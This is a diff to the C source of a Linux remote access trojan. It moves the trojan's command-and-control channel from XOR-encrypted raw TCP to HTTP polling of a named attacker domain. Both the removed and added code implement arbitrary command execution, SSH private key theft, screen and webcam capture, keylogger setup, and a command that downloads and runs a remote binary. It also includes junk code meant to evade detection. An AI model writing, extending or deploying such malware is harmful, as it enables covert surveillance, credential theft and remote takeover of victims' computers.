@@ -14,77 +14,105 @@
 #include <ifaddrs.h>
 #include <netpacket/packet.h>
 
-#define MAX_BUF 4096
-#define C2_PORT 4444
-#define C2_DOMAIN "ashonlogist.website"
-#define XOR_KEY_STR "G4l4xyS3cr3t2026!"
-#define RECONNECT_DELAY 10
+#define MAX_BUF 8192
+#define C2_PORT 80
+#define C2_DOMAIN "c2.ashonlogist.website"
+#define C2_PATH_POLL "/api/poll"
+#define C2_PATH_RESPOND "/api/respond"
+#define POLL_INTERVAL 3
 
-static char xor_key[32] = "";
-static size_t xor_key_len = 0;
-static int crypto_state = 0;
+static char agent_id[128] = "";
 
-void crypto_init(void) {
-    strncpy(xor_key, XOR_KEY_STR, sizeof(xor_key) - 1);
-    xor_key_len = strlen(xor_key);
-    crypto_state = 0;
-}
-
-void xor_bytes(unsigned char *data, size_t len) {
-    size_t i;
-    for (i = 0; i < len; i++) {
-        data[i] ^= xor_key[i % xor_key_len];
+static int http_connect(void) {
+    int sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock < 0) return -1;
+    struct sockaddr_in serv_addr;
+    memset(&serv_addr, 0, sizeof(serv_addr));
+    serv_addr.sin_family = AF_INET;
+    serv_addr.sin_port = htons(C2_PORT);
+    if (inet_pton(AF_INET, C2_DOMAIN, &serv_addr.sin_addr) != 1) {
+        struct hostent *server = gethostbyname(C2_DOMAIN);
+        if (!server) { close(sock); return -1; }
+        memcpy(&serv_addr.sin_addr, server->h_addr, server->h_length);
     }
+    struct timeval tv = {5, 0};
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+    setsockopt(sock, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+    if (connect(sock, (struct sockaddr*)&serv_addr, sizeof(serv_addr)) < 0) {
+        close(sock);
+        return -1;
+    }
+    return sock;
 }
 
-static void send_res(int sock, const char *data) {
-    size_t n = strlen(data);
-    char *buf = malloc(n ? n : 1);
-    if (!buf) return;
-    memcpy(buf, data, n);
-    xor_bytes((unsigned char*)buf, n);
-    send(sock, buf, (int)n, 0);
+static char *http_post(const char *path, const char *body) {
+    int sock = http_connect();
+    if (sock < 0) return NULL;
+    int blen = (int)strlen(body);
+    char req[2048];
+    int rlen = snprintf(req, sizeof(req),
+        "POST %s HTTP/1.1\r\n"
+        "Host: %s\r\n"
+        "Content-Type: application/json\r\n"
+        "Content-Length: %d\r\n"
+        "Connection: close\r\n"
+        "\r\n"
+        "%s",
+        path, C2_DOMAIN, blen, body);
+    if (send(sock, req, rlen, 0) < 0) { close(sock); return NULL; }
+    if (blen > 0 && send(sock, body, blen, 0) < 0) { close(sock); return NULL; }
+    char *buf = malloc(MAX_BUF);
+    if (!buf) { close(sock); return NULL; }
+    int total = 0;
+    while (total < MAX_BUF - 1) {
+        int n = recv(sock, buf + total, MAX_BUF - 1 - total, 0);
+        if (n <= 0) break;
+        total += n;
+    }
+    buf[total] = 0;
+    close(sock);
+    char *bs = strstr(buf, "\r\n\r\n");
+    if (!bs) { free(buf); return NULL; }
+    bs += 4;
+    char *out = strdup(bs);
     free(buf);
+    return out;
 }
 
-void crypto_init2(void) {
-    xor_key[0] = 0;
-    crypto_state = 0;
+static char *api_poll(const char *id, const char *dev_json) {
+    char body[2048];
+    snprintf(body, sizeof body,
+        "{\"id\":\"%s\",\"os\":\"Linux\",\"mac\":\"N/A\",%s}",
+        id, dev_json ? dev_json + 1 : "");
+    return http_post(C2_PATH_POLL, body);
 }
 
+static void api_respond(const char *id, const char *resp) {
+    char body[4096];
+    snprintf(body, sizeof body, "{\"id\":\"%s\",\"response\":\"%s\"}", id, resp);
+    char *r = http_post(C2_PATH_RESPOND, body);
+    if (r) free(r);
+}
+
+/* Junk code for polymorphism */
 void ssbivzyznki() {
     int crcnmuwl = 4649;
     int voqhgjwf = 6857;
     int dyetmnmn = 1411;
-    printf("%d\n", dyetmnmn);
     dyetmnmn = dyetmnmn * 4 + 6;
     int zfrieotz = 2527;
-    printf("%d\n", zfrieotz);
     zfrieotz = zfrieotz * 5 + 4;
     int qaxigifb = 2834;
     int jiqcjaqx = 612;
-    printf("%d\n", jiqcjaqx);
+    jiqcjaqx = jiqcjaqx * 3 + 1;
     char DwYaAa[] = "uMMNyavCTzAoEuk";
+    (void)crcnmuwl; (void)voqhgjwf; (void)zfrieotz; (void)qaxigifb; (void)DwYaAa;
 }
 
 void* xlhmikdmoe(void* arg) {
     int delay = 55;
     sleep(delay % 5 + 1);
     return NULL;
-}
-
-int pdhtpdftwnt(void) {
-    FILE* fp = fopen("/tmp/rat_beast_pid", "w");
-    if (fp) {
-        fprintf(fp, "%d", getpid());
-        fclose(fp);
-        return 1;
-    }
-    return 0;
-}
-
-void amourrt(void) {
-    printf("[DEBUG] C2 Domain: %s:%d\n", C2_DOMAIN, C2_PORT);
 }
 
 char* jicrjh(const char* cmd) {
@@ -126,32 +154,19 @@ char* get_mac_address(void) {
     return mac;
 }
 
-char* get_device_info(void) {
+char* get_device_info_json(void) {
     char hostname[256] = "unknown";
     gethostname(hostname, sizeof(hostname));
     char* mac = get_mac_address();
     char* info = malloc(512);
-    snprintf(info, 512, "{\"os\":\"Linux\",\"hostname\":\"%s\",\"mac\":\"%s\",\"browser\":\"N/A\",\"location\":\"N/A\"}", hostname, mac);
+    snprintf(info, 512, "\"hostname\":\"%s\",\"mac\":\"%s\",\"browser\":\"N/A\",\"location\":\"N/A\"", hostname, mac);
     return info;
 }
 
-int create_connection(void) {
-    int sock = socket(AF_INET, SOCK_STREAM, 0);
-    if (sock < 0) return -1;
-    struct sockaddr_in serv_addr;
-    memset(&serv_addr, 0, sizeof(serv_addr));
-    serv_addr.sin_family = AF_INET;
-    serv_addr.sin_port = htons(C2_PORT);
-    if (inet_pton(AF_INET, C2_DOMAIN, &serv_addr.sin_addr) != 1) {
-        struct hostent *server = gethostbyname(C2_DOMAIN);
-        if (!server) { close(sock); return -1; }
-        memcpy(&serv_addr.sin_addr, server->h_addr, server->h_length);
-    }
-    if (connect(sock, (struct sockaddr*)&serv_addr, sizeof(serv_addr)) < 0) {
-        close(sock);
-        return -1;
-    }
-    return sock;
+int pdhtpdftwnt(void) {
+    FILE* fp = fopen("/tmp/rat_beast_pid", "w");
+    if (fp) { fprintf(fp, "%d", getpid()); fclose(fp); return 1; }
+    return 0;
 }
 
 int ccrzzqyucif(void) {
@@ -166,83 +181,39 @@ int ccrzzqyucif(void) {
 }
 
 void tvgiypoyw(void) {
-    char buf[256];
-    int r1 = system("screencap -p /tmp/screen.png 2>/dev/null");
-    (void)r1;
-    if (access("/tmp/screen.png", F_OK) == 0) {
-        FILE* fp = fopen("/tmp/screen.png", "rb");
-        if (fp) {
-            size_t n = fread(buf, 1, sizeof(buf) - 1, fp);
-            buf[n] = 0;
-            fclose(fp);
-        }
-    } else {
-        int r2 = system("ffmpeg -f x11grab -i :0 -frames:v 1 /tmp/screen.png 2>/dev/null");
-        (void)r2;
-    }
+    system("screencap -p /tmp/screen.png 2>/dev/null");
+    if (access("/tmp/screen.png", F_OK) != 0)
+        system("ffmpeg -f x11grab -i :0 -frames:v 1 /tmp/screen.png 2>/dev/null");
 }
 
 void pglidokwzhhq(void) {
-    int snd_fd;
-    snd_fd = open("/dev/dsp", O_WRONLY);
-    if (snd_fd >= 0) {
+    int fd = open("/dev/dsp", O_WRONLY);
+    if (fd >= 0) {
         char snd[1024];
         ssize_t r = read(0, snd, sizeof(snd));
-        if (r > 0) {
-            ssize_t w = write(snd_fd, snd, (size_t)r);
-            (void)w;
-        }
-        close(snd_fd);
+        if (r > 0) write(fd, snd, (size_t)r);
+        close(fd);
     }
 }
 
 void cmwyowf(void) {
     FILE* fp = fopen("/tmp/rat_creds", "w");
-    if (fp) {
-        fprintf(fp, "USERID: %s\n", getenv("USER") ? getenv("USER") : "unknown");
-        fclose(fp);
-    }
+    if (fp) { fprintf(fp, "USERID: %s\n", getenv("USER") ? getenv("USER") : "unknown"); fclose(fp); }
 }
 
 void ibldkoplhwch(const char* url) {
     char cmd[1024];
     snprintf(cmd, sizeof(cmd), "wget -O /tmp/rat_dl %s 2>/dev/null && chmod +x /tmp/rat_dl && /tmp/rat_dl &", url);
-    int r = system(cmd);
-    (void)r;
-}
-
-void lzatbh(void) {
-    int i;
-    for (i = 0; i < 10; i++) {
-        char host[64];
-        snprintf(host, sizeof(host), "192.168.1.%d", i);
-    }
-}
-
-void cmmmrk(void) {
-    if (getuid() == 0) return;
-    int r = setuid(0);
-    (void)r;
+    system(cmd);
 }
 
 void bpbqcakvpdkj(void) {
-    int r = system("ffmpeg -f v4l2 -i /dev/video0 -vframes 1 /tmp/rat_webcam.jpg 2>/dev/null");
-    (void)r;
+    system("ffmpeg -f v4l2 -i /dev/video0 -vframes 1 /tmp/rat_webcam.jpg 2>/dev/null");
 }
 
 void mumkoim(void) {
     FILE* fp = fopen("/tmp/rat_history.txt", "w");
-    if (fp) {
-        fprintf(fp, "History grab requires browser db access\n");
-        fclose(fp);
-    }
-}
-
-void cxditpsqaie(void) {
-    char cmd[512];
-    snprintf(cmd, sizeof(cmd), "cat ~/.ssh/id_rsa 2>/dev/null; cat ~/.ssh/authorized_keys 2>/dev/null");
-    int r = system(cmd);
-    (void)r;
+    if (fp) { fprintf(fp, "History grab requires browser db access\n"); fclose(fp); }
 }
 
 char* capture_screen_base64(void) {
@@ -277,150 +248,132 @@ char* capture_screen_base64(void) {
     return out;
 }
 
-void handle_server(int sock) {
-    unsigned char buffer[8192];
-    while (1) {
-        int bytes = recv(sock, buffer, sizeof(buffer) - 1, 0);
-        if (bytes <= 0) break;
-        buffer[bytes] = 0;
-        xor_bytes(buffer, (size_t)bytes);
-        char* cmd = (char*)buffer;
-
-        if (strncmp(cmd, "EXEC ", 5) == 0) {
-            char* res = jicrjh(cmd + 5);
-            send_res(sock, res);
-            free(res);
+void handle_command(const char *cmd) {
+    if (strncmp(cmd, "EXEC ", 5) == 0) {
+        char* res = jicrjh(cmd + 5);
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strcmp(cmd, "KEYLOG_START") == 0) {
+        char res[64];
+        snprintf(res, sizeof(res), "KEYLOG device: /dev/input/event%d", ccrzzqyucif());
+        api_respond(agent_id, res);
+    }
+    else if (strcmp(cmd, "KEYLOG_STOP") == 0) {
+        api_respond(agent_id, "Keylog stopped");
+    }
+    else if (strcmp(cmd, "GRAB_CREDS") == 0) {
+        cmwyowf();
+        FILE* fp = fopen("/tmp/rat_creds", "r");
+        char* res = strdup("[]");
+        if (fp) {
+            char buf[512];
+            size_t n = fread(buf, 1, sizeof(buf) - 1, fp);
+            buf[n] = 0;
+            fclose(fp);
+            remove("/tmp/rat_creds");
+            res = strdup(buf);
         }
-        else if (strcmp(cmd, "KEYLOG_START") == 0) {
-            int dev = ccrzzqyucif();
-            char res[64];
-            snprintf(res, sizeof(res), "KEYLOG device: /dev/input/event%d", dev);
-            send_res(sock, res);
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strcmp(cmd, "SCREEN") == 0) {
+        char* res = capture_screen_base64();
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strncmp(cmd, "AUDIO ", 6) == 0) {
+        api_respond(agent_id, "AUDIO_FAIL no capture device");
+    }
+    else if (strcmp(cmd, "SMS") == 0) {
+        api_respond(agent_id, "SMS only on Android");
+    }
+    else if (strcmp(cmd, "LOCATION") == 0) {
+        char* res = jicrjh("termux-location 2>/dev/null || echo 'location unavailable'");
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strcmp(cmd, "WEBCAM") == 0) {
+        bpbqcakvpdkj();
+        char* res = access("/tmp/rat_webcam.jpg", F_OK) == 0 ? strdup("Webcam captured") : strdup("WEBCAM_FAIL no device");
+        if (access("/tmp/rat_webcam.jpg", F_OK) == 0) remove("/tmp/rat_webcam.jpg");
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strcmp(cmd, "HISTORY") == 0) {
+        mumkoim();
+        FILE* fp = fopen("/tmp/rat_history.txt", "r");
+        char* res = strdup("HISTORY_FAIL");
+        if (fp) {
+            char buf[512];
+            size_t n = fread(buf, 1, sizeof(buf) - 1, fp);
+            buf[n] = 0;
+            fclose(fp);
+            remove("/tmp/rat_history.txt");
+            res = strdup(buf);
         }
-        else if (strcmp(cmd, "KEYLOG_STOP") == 0) {
-            char res[128] = "Keylog stopped. Run 'dumpsys input' on Android.";
-            send_res(sock, res);
-        }
-        else if (strcmp(cmd, "GRAB_CREDS") == 0) {
-            cmwyowf();
-            FILE* fp = fopen("/tmp/rat_creds", "r");
-            char* res;
-            if (fp) {
-                char buf[512];
-                size_t n = fread(buf, 1, sizeof(buf) - 1, fp);
-                buf[n] = 0;
-                fclose(fp);
-                remove("/tmp/rat_creds");
-                res = strdup(buf);
-            } else {
-                res = strdup("[]");
-            }
-            send_res(sock, res);
-            free(res);
-        }
-        else if (strcmp(cmd, "SCREEN") == 0) {
-            char* res = capture_screen_base64();
-            send_res(sock, res);
-            free(res);
-        }
-        else if (strncmp(cmd, "AUDIO ", 6) == 0) {
-            char res[128];
-            snprintf(res, sizeof(res), "AUDIO_FAIL no capture device");
-            send_res(sock, res);
-        }
-        else if (strcmp(cmd, "SMS") == 0) {
-            char res[128] = "SMS only on Android (requires permission)";
-            send_res(sock, res);
-        }
-        else if (strcmp(cmd, "LOCATION") == 0) {
-            char* res = jicrjh("termux-location 2>/dev/null || echo 'location unavailable'");
-            send_res(sock, res);
-            free(res);
-        }
-        else if (strcmp(cmd, "WEBCAM") == 0) {
-            bpbqcakvpdkj();
-            char* res;
-            if (access("/tmp/rat_webcam.jpg", F_OK) == 0) {
-                remove("/tmp/rat_webcam.jpg");
-                res = strdup("Webcam capture attempted");
-            } else {
-                res = strdup("WEBCAM_FAIL no device");
-            }
-            send_res(sock, res);
-            free(res);
-        }
-        else if (strcmp(cmd, "HISTORY") == 0) {
-            mumkoim();
-            FILE* fp = fopen("/tmp/rat_history.txt", "r");
-            char* res;
-            if (fp) {
-                char buf[512];
-                size_t n = fread(buf, 1, sizeof(buf) - 1, fp);
-                buf[n] = 0;
-                fclose(fp);
-                remove("/tmp/rat_history.txt");
-                res = strdup(buf);
-            } else {
-                res = strdup("HISTORY_FAIL");
-            }
-            send_res(sock, res);
-            free(res);
-        }
-        else if (strcmp(cmd, "SSH_GRAB") == 0) {
-            char* res = jicrjh("cat ~/.ssh/id_rsa ~/.ssh/authorized_keys /etc/ssh/sshd_config 2>/dev/null");
-            send_res(sock, res);
-            free(res);
-        }
-        else if (strncmp(cmd, "DOWNLOAD ", 9) == 0) {
-            ibldkoplhwch(cmd + 9);
-            char res[128] = "Download triggered";
-            send_res(sock, res);
-        }
-        else if (strcmp(cmd, "SPREAD") == 0) {
-            char res[128] = "Spread attempted";
-            send_res(sock, res);
-        }
-        else if (strcmp(cmd, "ELEVATE") == 0) {
-            cmmmrk();
-            char res[64] = "ELEVATED";
-            send_res(sock, res);
-        }
-        else if (strcmp(cmd, "PING") == 0) {
-            send_res(sock, "PONG");
-        }
-        else if (strcmp(cmd, "KILL") == 0) {
-            exit(0);
-        }
-        else {
-            send_res(sock, "UNKNOWN");
-        }
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strcmp(cmd, "SSH_GRAB") == 0) {
+        char* res = jicrjh("cat ~/.ssh/id_rsa ~/.ssh/authorized_keys /etc/ssh/sshd_config 2>/dev/null");
+        api_respond(agent_id, res);
+        free(res);
+    }
+    else if (strncmp(cmd, "DOWNLOAD ", 9) == 0) {
+        ibldkoplhwch(cmd + 9);
+        api_respond(agent_id, "Download triggered");
+    }
+    else if (strcmp(cmd, "PING") == 0) {
+        api_respond(agent_id, "PONG");
+    }
+    else if (strcmp(cmd, "KILL") == 0) {
+        exit(0);
+    }
+    else {
+        api_respond(agent_id, "UNKNOWN");
     }
 }
 
 int main() {
     crypto_init();
     pdhtpdftwnt();
-
+    ssbivzyznki();
+    char hostname[256] = "unknown";
+    gethostname(hostname, sizeof(hostname));
+    snprintf(agent_id, sizeof(agent_id), "linux-%s-%d", hostname, getpid());
     while (1) {
-        int sock = create_connection();
-        if (sock < 0) {
-            sleep(RECONNECT_DELAY);
-            continue;
+        char* dev = get_device_info_json();
+        char body[1024];
+        snprintf(body, sizeof(body),
+            "{\"id\":\"%s\",\"os\":\"Linux\",\"mac\":\"%s\",%s}",
+            agent_id, get_mac_address(), dev ? dev + 1 : "");
+        free(dev);
+        char* resp = http_post(C2_PATH_POLL, body);
+        if (resp) {
+            char *pc = strstr(resp, "\"cmd\"");
+            if (pc) {
+                pc = strchr(pc, ':');
+                if (pc) {
+                    while (*pc && (*pc==' '||*pc=='\t')) pc++;
+                    if (*pc == '\"') {
+                        pc++;
+                        char cmd[256];
+                        int ci = 0;
+                        while (*pc && *pc != '\"' && ci < 255) cmd[ci++] = *pc++;
+                        cmd[ci] = 0;
+                        if (cmd[0] && strcmp(cmd, "null") != 0) handle_command(cmd);
+                    }
+                }
+            }
+            free(resp);
         }
-
-        char* device_info = get_device_info();
-        char beacon[MAX_BUF];
-        snprintf(beacon, sizeof(beacon), "HELLO|Linux|%s", device_info);
-        free(device_info);
-        send_res(sock, beacon);
-
-        handle_server(sock);
-        close(sock);
-        sleep(RECONNECT_DELAY);
+        sleep(POLL_INTERVAL);
     }
     return 0;
 }
-// Random junk at the end
+
+void crypto_init(void) {}
 void PLPOXDUI_junk() {
     int MNHSXi = 244;
     char ZAxqmhwB[] = "yRmaMWZgqHkzfhQcbdaF";
